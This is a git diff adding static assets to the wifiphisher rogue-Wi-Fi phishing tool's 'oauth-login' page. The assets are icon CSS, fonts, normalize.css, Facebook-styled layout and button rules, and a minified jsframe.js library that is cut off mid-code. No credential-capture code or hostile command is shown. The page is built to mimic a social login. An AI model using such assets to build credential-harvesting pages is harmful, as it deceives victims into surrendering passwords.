++  content: "\f20d";
++}
++.fa-connectdevelop:before {
++  content: "\f20e";
++}
++.fa-dashcube:before {
++  content: "\f210";
++}
++.fa-forumbee:before {
++  content: "\f211";
++}
++.fa-leanpub:before {
++  content: "\f212";
++}
++.fa-sellsy:before {
++  content: "\f213";
++}
++.fa-shirtsinbulk:before {
++  content: "\f214";
++}
++.fa-simplybuilt:before {
++  content: "\f215";
++}
++.fa-skyatlas:before {
++  content: "\f216";
++}
++.fa-cart-plus:before {
++  content: "\f217";
++}
++.fa-cart-arrow-down:before {
++  content: "\f218";
++}
++.fa-diamond:before {
++  content: "\f219";
++}
++.fa-ship:before {
++  content: "\f21a";
++}
++.fa-user-secret:before {
++  content: "\f21b";
++}
++.fa-motorcycle:before {
++  content: "\f21c";
++}
++.fa-street-view:before {
++  content: "\f21d";
++}
++.fa-heartbeat:before {
++  content: "\f21e";
++}
++.fa-venus:before {
++  content: "\f221";
++}
++.fa-mars:before {
++  content: "\f222";
++}
++.fa-mercury:before {
++  content: "\f223";
++}
++.fa-intersex:before,
++.fa-transgender:before {
++  content: "\f224";
++}
++.fa-transgender-alt:before {
++  content: "\f225";
++}
++.fa-venus-double:before {
++  content: "\f226";
++}
++.fa-mars-double:before {
++  content: "\f227";
++}
++.fa-venus-mars:before {
++  content: "\f228";
++}
++.fa-mars-stroke:before {
++  content: "\f229";
++}
++.fa-mars-stroke-v:before {
++  content: "\f22a";
++}
++.fa-mars-stroke-h:before {
++  content: "\f22b";
++}
++.fa-neuter:before {
++  content: "\f22c";
++}
++.fa-genderless:before {
++  content: "\f22d";
++}
++.fa-facebook-official:before {
++  content: "\f230";
++}
++.fa-pinterest-p:before {
++  content: "\f231";
++}
++.fa-whatsapp:before {
++  content: "\f232";
++}
++.fa-server:before {
++  content: "\f233";
++}
++.fa-user-plus:before {
++  content: "\f234";
++}
++.fa-user-times:before {
++  content: "\f235";
++}
++.fa-hotel:before,
++.fa-bed:before {
++  content: "\f236";
++}
++.fa-viacoin:before {
++  content: "\f237";
++}
++.fa-train:before {
++  content: "\f238";
++}
++.fa-subway:before {
++  content: "\f239";
++}
++.fa-medium:before {
++  content: "\f23a";
++}
++.fa-yc:before,
++.fa-y-combinator:before {
++  content: "\f23b";
++}
++.fa-optin-monster:before {
++  content: "\f23c";
++}
++.fa-opencart:before {
++  content: "\f23d";
++}
++.fa-expeditedssl:before {
++  content: "\f23e";
++}
++.fa-battery-4:before,
++.fa-battery:before,
++.fa-battery-full:before {
++  content: "\f240";
++}
++.fa-battery-3:before,
++.fa-battery-three-quarters:before {
++  content: "\f241";
++}
++.fa-battery-2:before,
++.fa-battery-half:before {
++  content: "\f242";
++}
++.fa-battery-1:before,
++.fa-battery-quarter:before {
++  content: "\f243";
++}
++.fa-battery-0:before,
++.fa-battery-empty:before {
++  content: "\f244";
++}
++.fa-mouse-pointer:before {
++  content: "\f245";
++}
++.fa-i-cursor:before {
++  content: "\f246";
++}
++.fa-object-group:before {
++  content: "\f247";
++}
++.fa-object-ungroup:before {
++  content: "\f248";
++}
++.fa-sticky-note:before {
++  content: "\f249";
++}
++.fa-sticky-note-o:before {
++  content: "\f24a";
++}
++.fa-cc-jcb:before {
++  content: "\f24b";
++}
++.fa-cc-diners-club:before {
++  content: "\f24c";
++}
++.fa-clone:before {
++  content: "\f24d";
++}
++.fa-balance-scale:before {
++  content: "\f24e";
++}
++.fa-hourglass-o:before {
++  content: "\f250";
++}
++.fa-hourglass-1:before,
++.fa-hourglass-start:before {
++  content: "\f251";
++}
++.fa-hourglass-2:before,
++.fa-hourglass-half:before {
++  content: "\f252";
++}
++.fa-hourglass-3:before,
++.fa-hourglass-end:before {
++  content: "\f253";
++}
++.fa-hourglass:before {
++  content: "\f254";
++}
++.fa-hand-grab-o:before,
++.fa-hand-rock-o:before {
++  content: "\f255";
++}
++.fa-hand-stop-o:before,
++.fa-hand-paper-o:before {
++  content: "\f256";
++}
++.fa-hand-scissors-o:before {
++  content: "\f257";
++}
++.fa-hand-lizard-o:before {
++  content: "\f258";
++}
++.fa-hand-spock-o:before {
++  content: "\f259";
++}
++.fa-hand-pointer-o:before {
++  content: "\f25a";
++}
++.fa-hand-peace-o:before {
++  content: "\f25b";
++}
++.fa-trademark:before {
++  content: "\f25c";
++}
++.fa-registered:before {
++  content: "\f25d";
++}
++.fa-creative-commons:before {
++  content: "\f25e";
++}
++.fa-gg:before {
++  content: "\f260";
++}
++.fa-gg-circle:before {
++  content: "\f261";
++}
++.fa-tripadvisor:before {
++  content: "\f262";
++}
++.fa-odnoklassniki:before {
++  content: "\f263";
++}
++.fa-odnoklassniki-square:before {
++  content: "\f264";
++}
++.fa-get-pocket:before {
++  content: "\f265";
++}
++.fa-wikipedia-w:before {
++  content: "\f266";
++}
++.fa-safari:before {
++  content: "\f267";
++}
++.fa-chrome:before {
++  content: "\f268";
++}
++.fa-firefox:before {
++  content: "\f269";
++}
++.fa-opera:before {
++  content: "\f26a";
++}
++.fa-internet-explorer:before {
++  content: "\f26b";
++}
++.fa-tv:before,
++.fa-television:before {
++  content: "\f26c";
++}
++.fa-contao:before {
++  content: "\f26d";
++}
++.fa-500px:before {
++  content: "\f26e";
++}
++.fa-amazon:before {
++  content: "\f270";
++}
++.fa-calendar-plus-o:before {
++  content: "\f271";
++}
++.fa-calendar-minus-o:before {
++  content: "\f272";
++}
++.fa-calendar-times-o:before {
++  content: "\f273";
++}
++.fa-calendar-check-o:before {
++  content: "\f274";
++}
++.fa-industry:before {
++  content: "\f275";
++}
++.fa-map-pin:before {
++  content: "\f276";
++}
++.fa-map-signs:before {
++  content: "\f277";
++}
++.fa-map-o:before {
++  content: "\f278";
++}
++.fa-map:before {
++  content: "\f279";
++}
++.fa-commenting:before {
++  content: "\f27a";
++}
++.fa-commenting-o:before {
++  content: "\f27b";
++}
++.fa-houzz:before {
++  content: "\f27c";
++}
++.fa-vimeo:before {
++  content: "\f27d";
++}
++.fa-black-tie:before {
++  content: "\f27e";
++}
++.fa-fonticons:before {
++  content: "\f280";
++}
++.fa-reddit-alien:before {
++  content: "\f281";
++}
++.fa-edge:before {
++  content: "\f282";
++}
++.fa-credit-card-alt:before {
++  content: "\f283";
++}
++.fa-codiepie:before {
++  content: "\f284";
++}
++.fa-modx:before {
++  content: "\f285";
++}
++.fa-fort-awesome:before {
++  content: "\f286";
++}
++.fa-usb:before {
++  content: "\f287";
++}
++.fa-product-hunt:before {
++  content: "\f288";
++}
++.fa-mixcloud:before {
++  content: "\f289";
++}
++.fa-scribd:before {
++  content: "\f28a";
++}
++.fa-pause-circle:before {
++  content: "\f28b";
++}
++.fa-pause-circle-o:before {
++  content: "\f28c";
++}
++.fa-stop-circle:before {
++  content: "\f28d";
++}
++.fa-stop-circle-o:before {
++  content: "\f28e";
++}
++.fa-shopping-bag:before {
++  content: "\f290";
++}
++.fa-shopping-basket:before {
++  content: "\f291";
++}
++.fa-hashtag:before {
++  content: "\f292";
++}
++.fa-bluetooth:before {
++  content: "\f293";
++}
++.fa-bluetooth-b:before {
++  content: "\f294";
++}
++.fa-percent:before {
++  content: "\f295";
++}
++.fa-gitlab:before {
++  content: "\f296";
++}
++.fa-wpbeginner:before {
++  content: "\f297";
++}
++.fa-wpforms:before {
++  content: "\f298";
++}
++.fa-envira:before {
++  content: "\f299";
++}
++.fa-universal-access:before {
++  content: "\f29a";
++}
++.fa-wheelchair-alt:before {
++  content: "\f29b";
++}
++.fa-question-circle-o:before {
++  content: "\f29c";
++}
++.fa-blind:before {
++  content: "\f29d";
++}
++.fa-audio-description:before {
++  content: "\f29e";
++}
++.fa-volume-control-phone:before {
++  content: "\f2a0";
++}
++.fa-braille:before {
++  content: "\f2a1";
++}
++.fa-assistive-listening-systems:before {
++  content: "\f2a2";
++}
++.fa-asl-interpreting:before,
++.fa-american-sign-language-interpreting:before {
++  content: "\f2a3";
++}
++.fa-deafness:before,
++.fa-hard-of-hearing:before,
++.fa-deaf:before {
++  content: "\f2a4";
++}
++.fa-glide:before {
++  content: "\f2a5";
++}
++.fa-glide-g:before {
++  content: "\f2a6";
++}
++.fa-signing:before,
++.fa-sign-language:before {
++  content: "\f2a7";
++}
++.fa-low-vision:before {
++  content: "\f2a8";
++}
++.fa-viadeo:before {
++  content: "\f2a9";
++}
++.fa-viadeo-square:before {
++  content: "\f2aa";
++}
++.fa-snapchat:before {
++  content: "\f2ab";
++}
++.fa-snapchat-ghost:before {
++  content: "\f2ac";
++}
++.fa-snapchat-square:before {
++  content: "\f2ad";
++}
++.fa-pied-piper:before {
++  content: "\f2ae";
++}
++.fa-first-order:before {
++  content: "\f2b0";
++}
++.fa-yoast:before {
++  content: "\f2b1";
++}
++.fa-themeisle:before {
++  content: "\f2b2";
++}
++.fa-google-plus-circle:before,
++.fa-google-plus-official:before {
++  content: "\f2b3";
++}
++.fa-fa:before,
++.fa-font-awesome:before {
++  content: "\f2b4";
++}
++.fa-handshake-o:before {
++  content: "\f2b5";
++}
++.fa-envelope-open:before {
++  content: "\f2b6";
++}
++.fa-envelope-open-o:before {
++  content: "\f2b7";
++}
++.fa-linode:before {
++  content: "\f2b8";
++}
++.fa-address-book:before {
++  content: "\f2b9";
++}
++.fa-address-book-o:before {
++  content: "\f2ba";
++}
++.fa-vcard:before,
++.fa-address-card:before {
++  content: "\f2bb";
++}
++.fa-vcard-o:before,
++.fa-address-card-o:before {
++  content: "\f2bc";
++}
++.fa-user-circle:before {
++  content: "\f2bd";
++}
++.fa-user-circle-o:before {
++  content: "\f2be";
++}
++.fa-user-o:before {
++  content: "\f2c0";
++}
++.fa-id-badge:before {
++  content: "\f2c1";
++}
++.fa-drivers-license:before,
++.fa-id-card:before {
++  content: "\f2c2";
++}
++.fa-drivers-license-o:before,
++.fa-id-card-o:before {
++  content: "\f2c3";
++}
++.fa-quora:before {
++  content: "\f2c4";
++}
++.fa-free-code-camp:before {
++  content: "\f2c5";
++}
++.fa-telegram:before {
++  content: "\f2c6";
++}
++.fa-thermometer-4:before,
++.fa-thermometer:before,
++.fa-thermometer-full:before {
++  content: "\f2c7";
++}
++.fa-thermometer-3:before,
++.fa-thermometer-three-quarters:before {
++  content: "\f2c8";
++}
++.fa-thermometer-2:before,
++.fa-thermometer-half:before {
++  content: "\f2c9";
++}
++.fa-thermometer-1:before,
++.fa-thermometer-quarter:before {
++  content: "\f2ca";
++}
++.fa-thermometer-0:before,
++.fa-thermometer-empty:before {
++  content: "\f2cb";
++}
++.fa-shower:before {
++  content: "\f2cc";
++}
++.fa-bathtub:before,
++.fa-s15:before,
++.fa-bath:before {
++  content: "\f2cd";
++}
++.fa-podcast:before {
++  content: "\f2ce";
++}
++.fa-window-maximize:before {
++  content: "\f2d0";
++}
++.fa-window-minimize:before {
++  content: "\f2d1";
++}
++.fa-window-restore:before {
++  content: "\f2d2";
++}
++.fa-times-rectangle:before,
++.fa-window-close:before {
++  content: "\f2d3";
++}
++.fa-times-rectangle-o:before,
++.fa-window-close-o:before {
++  content: "\f2d4";
++}
++.fa-bandcamp:before {
++  content: "\f2d5";
++}
++.fa-grav:before {
++  content: "\f2d6";
++}
++.fa-etsy:before {
++  content: "\f2d7";
++}
++.fa-imdb:before {
++  content: "\f2d8";
++}
++.fa-ravelry:before {
++  content: "\f2d9";
++}
++.fa-eercast:before {
++  content: "\f2da";
++}
++.fa-microchip:before {
++  content: "\f2db";
++}
++.fa-snowflake-o:before {
++  content: "\f2dc";
++}
++.fa-superpowers:before {
++  content: "\f2dd";
++}
++.fa-wpexplorer:before {
++  content: "\f2de";
++}
++.fa-meetup:before {
++  content: "\f2e0";
++}
++.sr-only {
++  position: absolute;
++  width: 1px;
++  height: 1px;
++  padding: 0;
++  margin: -1px;
++  overflow: hidden;
++  clip: rect(0, 0, 0, 0);
++  border: 0;
++}
++.sr-only-focusable:active,
++.sr-only-focusable:focus {
++  position: static;
++  width: auto;
++  height: auto;
++  margin: 0;
++  overflow: visible;
++  clip: auto;
++}
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/static/css/fonts.css b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/fonts.css
+new file mode 100644
+index 00000000..f3cb6a57
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/fonts.css
+@@ -0,0 +1,21 @@
++@font-face {
++  font-family: 'Lato';
++  font-weight: 400;
++  font-style: normal;
++  src: url('/fonts/Lato-regular/Lato-regular.eot');
++  src: url('/fonts/Lato-regular/Lato-regular.eot?#iefix') format('embedded-opentype'),
++       local('Lato Regular'),
++       local('Lato-regular'),
++       url('../fonts/Lato-regular.woff2') format('woff2');
++}
++
++@font-face {
++  font-family: 'Lato';
++  font-weight: 700;
++  font-style: normal;
++  src: url('/fonts/Lato-700/Lato-700.eot');
++  src: url('/fonts/Lato-700/Lato-700.eot?#iefix') format('embedded-opentype'),
++       local('Lato Bold'),
++       local('Lato-700'),
++       url('../fonts/Lato-700.woff2') format('woff2');
++}
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/static/css/normalize.min.css b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/normalize.min.css
+new file mode 100644
+index 00000000..452a01fd
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/normalize.min.css
+@@ -0,0 +1 @@
++button,hr,input{overflow:visible}audio,canvas,progress,video{display:inline-block}progress,sub,sup{vertical-align:baseline}html{font-family:sans-serif;line-height:1.15;-ms-text-size-adjust:100%;-webkit-text-size-adjust:100%}body{margin:0} menu,article,aside,details,footer,header,nav,section{display:block}h1{font-size:2em;margin:.67em 0}figcaption,figure,main{display:block}figure{margin:1em 40px}hr{box-sizing:content-box;height:0}code,kbd,pre,samp{font-family:monospace,monospace;font-size:1em}a{background-color:transparent;-webkit-text-decoration-skip:objects}a:active,a:hover{outline-width:0}abbr[title]{border-bottom:none;text-decoration:underline;text-decoration:underline dotted}b,strong{font-weight:bolder}dfn{font-style:italic}mark{background-color:#ff0;color:#000}small{font-size:80%}sub,sup{font-size:75%;line-height:0;position:relative}sub{bottom:-.25em}sup{top:-.5em}audio:not([controls]){display:none;height:0}img{border-style:none}svg:not(:root){overflow:hidden}button,input,optgroup,select,textarea{font-family:sans-serif;font-size:100%;line-height:1.15;margin:0}button,input{}button,select{text-transform:none}[type=submit], [type=reset],button,html [type=button]{-webkit-appearance:button}[type=button]::-moz-focus-inner,[type=reset]::-moz-focus-inner,[type=submit]::-moz-focus-inner,button::-moz-focus-inner{border-style:none;padding:0}[type=button]:-moz-focusring,[type=reset]:-moz-focusring,[type=submit]:-moz-focusring,button:-moz-focusring{outline:ButtonText dotted 1px}fieldset{border:1px solid silver;margin:0 2px;padding:.35em .625em .75em}legend{box-sizing:border-box;color:inherit;display:table;max-width:100%;padding:0;white-space:normal}progress{}textarea{overflow:auto}[type=checkbox],[type=radio]{box-sizing:border-box;padding:0}[type=number]::-webkit-inner-spin-button,[type=number]::-webkit-outer-spin-button{height:auto}[type=search]{-webkit-appearance:textfield;outline-offset:-2px}[type=search]::-webkit-search-cancel-button,[type=search]::-webkit-search-decoration{-webkit-appearance:none}::-webkit-file-upload-button{-webkit-appearance:button;font:inherit}summary{display:list-item}[hidden],template{display:none}/*# sourceMappingURL=normalize.min.css.map */
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/static/css/style.css b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/style.css
+index aeaa2203..4ab13580 100644
+--- a/wifiphisher/data/phishing-pages/oauth-login/html/static/css/style.css
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/style.css
+@@ -1,23 +1,70 @@
+ body {
+   background: #e9e9e9;
+-  color: #666666;
+-  font-family: 'RobotoDraft', 'Roboto', sans-serif;
+   font-size: 14px;
+   -webkit-font-smoothing: antialiased;
+   -moz-osx-font-smoothing: grayscale;
+ }
+ 
++#navwrapper {
++  width: 100%;
++  height: 95px;
++  background-color: #3b5998;
++}
++
++#navbar {
++  margin: 0 auto;
++  width:980px;
++  height:59px;
++}
++
++#contentwrapper {
++  width: 100%;
++  height: 606px;
++  background-color: #edf0f5;
++}
++
++#content {
++  margin: 0 auto;
++  width:980px;
++  padding-top:20px;
++}
++.login2-btn {
++  cursor: pointer;
++  background: #33b5e5;
++  width: 100%;
++  border: 0;
++  padding: 10px 15px;
++  color: #ffffff;
++  -webkit-transition: 0.3s ease;
++  transition: 0.3s ease;
++}
++
++/* add appropriate colors to fb, twitter and google buttons */
++.fb {
++  background-color: #3B5998;
++  color: white;
++  cursor:pointer;
++
++}
++
++.twitter {
++  background-color: #55ACEE;
++  color: white;
++  cursor:pointer;
++}
++
+ /* Pen Title */
+ .pen-title {
+   padding: 50px 0;
+   text-align: center;
+   letter-spacing: 2px;
+ }
+-.pen-title h1 {
++.pen-title h4, h1 {
+   margin: 0 0 20px;
+   font-size: 48px;
+   font-weight: 300;
+ }
++
+ .pen-title span {
+   font-size: 12px;
+ }
+@@ -29,12 +76,10 @@ body {
+   font-weight: 600;
+   text-decoration: none;
+ }
+-
+ /* Form Module */
+ .form-module {
+   position: relative;
+   background: #ffffff;
+-  max-width: 320px;
+   width: 100%;
+   border-top: 5px solid #33b5e5;
+   box-shadow: 0 0 3px rgba(0, 0, 0, 0.1);
+@@ -84,7 +129,7 @@ body {
+   display: block;
+ }
+ .form-module h2 {
+-  margin: 0 0 20px;
++  margin: 10px 1px 15px;
+   color: #33b5e5;
+   font-size: 18px;
+   font-weight: 400;
+@@ -94,6 +139,15 @@ body {
+   float: right;
+   margin-top: -50px;
+ }
++
++.logowrapper {
++  display: block;
++  padding: 10px 0;
++  margin: 9px;
++  font-family: Arial, Helvetica, sans-serif;
++}
++
++/* Form Module */
+ .form-module input {
+   outline: none;
+   display: block;
+@@ -110,19 +164,6 @@ body {
+   border: 1px solid #33b5e5;
+   color: #333333;
+ }
+-.login-btn {
+-  cursor: pointer;
+-  background: #33b5e5;
+-  width: 100%;
+-  border: 0;
+-  padding: 10px 15px;
+-  color: #ffffff;
+-  -webkit-transition: 0.3s ease;
+-  transition: 0.3s ease;
+-}
+-#btn1, #btn2  {
+-  cursor: pointer;
+-}
+ .login-btn:hover {
+   background: #178ab4;
+ }
+@@ -139,6 +180,9 @@ body {
+   color: #333333;
+   text-decoration: none;
+ }
++#btn1, #btn2  {
++  cursor: pointer;
++}
+ 
+ /* The Modal (background) */
+ .modal {
+@@ -153,6 +197,7 @@ body {
+     overflow: auto; /* Enable scroll if needed */
+     background-color: rgb(0,0,0); /* Fallback color */
+     background-color: rgba(0,0,0,0.4); /* Black w/ opacity */
++    line-height: 17px;
+ }
+ 
+ /* Modal Content */
+@@ -170,6 +215,40 @@ body {
+     animation-duration: 0.4s
+ }
+ 
++/* The Close Button */
++.close {
++    color: white;
++    float: right;
++    font-size: 28px;
++    font-weight: bold;
++position: relative;
++
++}
++
++/* Clear floats after the columns */
++.row:after {
++  content: "";
++  display: table;
++  clear: both;
++}
++
++
++
++/* hide some text on medium and large screens */
++.hide-md-lg {
++  display: none;
++}
++
++/* Two-column layout */
++.col {
++  float: center;
++  width: 79%;
++  margin: 25px;
++  padding: 0 0px;
++  margin-top: 6px;
++  text-align: center;
++}
++
+ /* Add Animation */
+ @-webkit-keyframes animatetop {
+     from {top:-300px; opacity:0} 
+@@ -180,15 +259,6 @@ body {
+     from {top:-300px; opacity:0}
+     to {top:0; opacity:1}
+ }
+-
+-/* The Close Button */
+-.close {
+-    color: white;
+-    float: right;
+-    font-size: 28px;
+-    font-weight: bold;
+-}
+-
+ .close:hover,
+ .close:focus {
+     color: #000;
+@@ -197,7 +267,7 @@ body {
+ }
+ 
+ .modal-header {
+-    padding: 2px 16px;
++    padding: 13px 16px;
+     background-color: #90C3D4;
+     color: white;
+ }
+@@ -212,3 +282,10 @@ body {
+     background-color: #5cb85c;
+     color: white;
+ }
++
++footer{ height:45px; bottom:0; }
++footer {
++ position: absolute;
++ bottom: 0;
++ width: 100%;
++}
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/static/js/jsframe.js b/wifiphisher/data/phishing-pages/oauth-login/html/static/js/jsframe.js
+new file mode 100644
+index 00000000..e783b3de
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/static/js/jsframe.js
+@@ -0,0 +1,22 @@
++/*MIT License
++
++Copyright (c) 2017 Tom Misawa
++
++Permission is hereby granted, free of charge, to any person obtaining a copy
++of this software and associated documentation files (the "Software"), to deal
++in the Software without restriction, including without limitation the rights
++to use, copy, modify, merge, publish, distribute, sublicense, and/or sell
++copies of the Software, and to permit persons to whom the Software is
++furnished to do so, subject to the following conditions:
++
++The above copyright notice and this permission notice shall be included in all
++copies or substantial portions of the Software.
++
++THE SOFTWARE IS PROVIDED "AS IS", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR
++IMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,
++FITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE
++AUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER
++LIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,
++OUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE
++SOFTWARE.*/
++!function(e,t){if("object"==typeof exports&&"object"==typeof module)module.exports=t();else if("function"==typeof define&&define.amd)define([],t);else{var r=t();for(var o in r)("object"==typeof exports?exports:e)[o]=r[o]}}(window,function(){return function(r){var o={};function n(e){if(o[e])return o[e].exports;var t=o[e]={i:e,l:!1,exports:{}};return r[e].call(t.exports,t,t.exports,n),t.l=!0,t.exports}return n.m=r,n.c=o,n.d=function(e,t,r){n.o(e,t)||Object.defineProperty(e,t,{enumerable:!0,get:r})},n.r=function(e){"undefined"!=typeof Symbol&&Symbol.toStringTag&&Object.defineProperty(e,Symbol.toStringTag,{value:"Module"}),Object.defineProperty(e,"__esModule",{value:!0})},n.t=function(t,e){if(1&e&&(t=n(t)),8&e)return t;if(4&e&&"object"==typeof t&&t&&t.__esModule)return t;var r=Object.create(null);if(n.r(r),Object.defineProperty(r,"default",{enumerable:!0,value:t}),2&e&&"string"!=typeof t)for(var o in t)n.d(r,o,function(e){return t[e]}.bind(null,o));return r},n.n=function(e){var t=e&&e.__esModule?function(){return e.default}:function(){return e};return n.d(t,"a",t),t},n.o=function(e,t){return Object.prototype.hasOwnProperty.call(e,t)},n.p="",n(n.s=4)}([function(e,t,r){"use strict";e.exports=function(r){var i=[];return i.toString=function(){return this.map(function(e){var t=function(e,t){var r=e[1]||"",o=e[3];if(!o)return r;if(t&&"function"==typeof btoa){var n=(i=o,"/*# sourceMappingURL=data:application/json;charset=utf-8;base64,"+btoa(unescape(encodeURIComponent(JSON.stringify(i))))+" */"),a=o.sources.map(function(e){return"/*# sourceURL="+o.sourceRoot+e+" */"});return[r].concat(a).concat([n]).join("\n")}var i;return[r].join("\n")}(e,r);return e[2]?"@media "+e[2]+"{"+t+"}":t}).join("")},i.i=function(e,t){"string"==typeof e&&(e=[[null,e,""]]);for(var r={},o=0;o<this.length;o++){var n=this[o][0];null!=n&&(r[n]=!0)}for(o=0;o<e.length;o++){var a=e[o];null!=a[0]&&r[a[0]]||(t&&!a[2]?a[2]=t:t&&(a[2]="("+a[2]+") and ("+t+")"),i.push(a))}},i}},function(e,t,o){var r,n,a,s={},d=(r=function(){return window&&document&&document.all&&!window.atob},function(){return void 0===n&&(n=r.apply(this,arguments)),n}),i=(a={},function(e,t){if("function"==typeof e)return e();if(void 0===a[e]){var r=function(e,t){return t?t.querySelector(e):document.querySelector(e)}.call(this,e,t);if(window.HTMLIFrameElement&&r instanceof window.HTMLIFrameElement)try{r=r.contentDocument.head}catch(e){r=null}a[e]=r}return a[e]}),u=null,p=0,l=[],m=o(7);function c(e,t){for(var r=0;r<e.length;r++){var o=e[r],n=s[o.id];if(n){n.refs++;for(var a=0;a<n.parts.length;a++)n.parts[a](o.parts[a]);for(;a<o.parts.length;a++)n.parts.push(C(o.parts[a],t))}else{var i=[];for(a=0;a<o.parts.length;a++)i.push(C(o.parts[a],t));s[o.id]={id:o.id,refs:1,parts:i}}}}function h(e,t){for(var r=[],o={},n=0;n<e.length;n++){var a=e[n],i=t.base?a[0]+t.base:a[0],l={css:a[1],media:a[2],sourceMap:a[3]};o[i]?o[i].parts.push(l):r.push(o[i]={id:i,parts:[l]})}return r}function f(e,t){var r=i(e.insertInto);if(!r)throw new Error("Couldn't find a style target. This probably means that the value for the 'insertInto' parameter is invalid.");var o=l[l.length-1];if("top"===e.insertAt)o?o.nextSibling?r.insertBefore(t,o.nextSibling):r.appendChild(t):r.insertBefore(t,r.firstChild),l.push(t);else if("bottom"===e.insertAt)r.appendChild(t);else{if("object"!=typeof e.insertAt||!e.insertAt.before)throw new Error("[Style Loader]\n\n Invalid value for parameter 'insertAt' ('options.insertAt') found.\n Must be 'top', 'bottom', or Object.\n (https://github.com/webpack-contrib/style-loader#insertat)\n");var n=i(e.insertAt.before,r);r.insertBefore(t,n)}}function y(e){if(null===e.parentNode)return!1;e.parentNode.removeChild(e);var t=l.indexOf(e);0<=t&&l.splice(t,1)}function b(e){var t=document.createElement("style");if(void 0===e.attrs.type&&(e.attrs.type="text/css"),void 0===e.attrs.nonce){var r=function(){0;return o.nc}();r&&(e.attrs.nonce=r)}return g(t,e.attrs),f(e,t),t}function g(t,r){Object.keys(r).forEach(function(e){t.setAttribute(e,r[e])})}function C(t,e){var r,o,n,a,i,l;if(e.transform&&t.css){if(!(a="function"==typeof e.transform?e.transform(t.css):e.transform.default(t.css)))return function(){};t.css=a}if(e.singleton){var s=p++;r=u||(u=b(e)),o=E.bind(null,r,s,!1),n=E.bind(null,r,s,!0)}else n=t.sourceMap&&"function"==typeof URL&&"function"==typeof URL.createObjectURL&&"function"==typeof URL.revokeObjectURL&&"function"==typeof Blob&&"function"==typeof btoa?(i=e,l=document.createElement("link"),void 0===i.attrs.type&&(i.attrs.type="text/css"),i.attrs.rel="stylesheet",g(l,i.attrs),f(i,l),o=function(e,t,r){var o=r.css,n=r.sourceMap,a=void 0===t.convertToAbsoluteUrls&&n;(t.convertToAbsoluteUrls||a)&&(o=m(o));n&&(o+="\n/*# sourceMappingURL=data:application/json;base64,"+btoa(unescape(encodeURIComponent(JSON.stringify(n))))+" */");var i=new Blob([o],{type:"text/css"}),l=e.href;e.href=URL.createObjectURL(i),l&&URL.revokeObjectURL(l)}.bind(null,r=l,e),function(){y(r),r.href&&URL.revokeObjectURL(r.href)}):(r=b(e),o=function(e,t){var r=t.css,o=t.media;o&&e.setAttribute("media",o);if(e.styleSheet)e.styleSheet.cssText=r;else{for(;e.firstChild;)e.removeChild(e.firstChild);e.appendChild(document.createTextNode(r))}}.bind(null,r),function(){y(r)});return o(t),function(e){if(e){if(e.css===t.css&&e.media===t.media&&e.sourceMap===t.sourceMap)return;o(t=e)}else n()}}e.exports=function(e,i){if("undefined"!=typeof DEBUG&&DEBUG&&"object"!=typeof document)throw new Error("The style-loader cannot be used in a non-browser environment");(i=i||{}).attrs="object"==typeof i.attrs?i.attrs:{},i.singleton||"boolean"==typeof i.singleton||(i.singleton=d()),i.insertInto||(i.insertInto="head"),i.insertAt||(i.insertAt="bottom");var l=h(e,i);return c(l,i),function(e){for(var t=[],r=0;r<l.length;r++){var o=l[r];(n=s[o.id]).refs--,t.push(n)}e&&c(h(e,i),i);for(r=0;r<t.length;r++){var n;if(0===(n=t[r]).refs){for(var a=0;a<n.parts.length;a++)n.parts[a]();delete s[n.id]}}}};var v,B=(v=[],function(e,t){return v[e]=t,v.filter(Boolean).join("\n")});function E(e,t,r,o){var n=r?"":o.css;if(e.styleSheet)e.styleSheet.cssText=B(t,n);else{var a=document.createTextNode(n),i=e.childNodes;i[t]&&e.removeChild(i[t]),i.length?e.insertBefore(a,i[t]):e.appendChild(a)}}},function(e,t,r){var a=r(9);function o(){this.fps=30,this.durationMillis=200,this.targetFrame=null,this._crrAlpha=1,this._toAlpha=1,this._crrWidth=0,this._crrHeight=0,this._toWidth=0,this._toHeight=0,this._toX=0,this._toY=0,this.pinnedAnimationEnabled=!1,this._pinX=0,this._pinY=0,this._pinAnchor=null}o.prototype.set=function(e){var t=this;t.targetFrame=e,t.fromWidth(e.getWidth()),t.fromHeight(e.getHeight()),t.toWidth(e.getWidth()),t.toHeight(e.getHeight());var r=e.getPosition();return t.fromPosition(r.x,r.y,r.anchor),t},o.prototype.get=function(){return this.targetFrame},o.prototype.setDuration=function(e){return this.durationMillis=e,this},o.prototype.setFPS=function(e){return this.fps=e,this},o.prototype.fromPosition=function(e,t,r){var o=this;return o.pinnedAnimationEnabled=!0,o._pinX=e,o._pinY=t,o.toPosition(e,t),r&&(o._pinAnchor=r),o},o.prototype.fromWidth=function(e){return this._crrWidth=e,this},o.prototype.fromHeight=function(e){return this._crrHeight=e,this},o.prototype.toWidth=function(e){return this._toWidth=e,this},o.prototype.toHeight=function(e){return this._toHeight=e,this},o.prototype.fromAlpha=function(e){return this._crrAlpha=e,this},o.prototype.toAlpha=function(e){return this._toAlpha=e,this},o.prototype.toPosition=function(e,t){return this._toX=e,this._toY=t,this},o.prototype.toX=function(e){return this._toX=e,this},o.prototype.toY=function(e){return this._toY=e,this},o.prototype.start=function(n,h){var f=this,y=f._crrWidth,b=f._crrHeight,g=f._pinX,C=f._pinY,v=f._crrAlpha;return new Promise(function(i,e){var l=parseInt(f.fps*(f.durationMillis/1e3));0==l&&(l=1);var 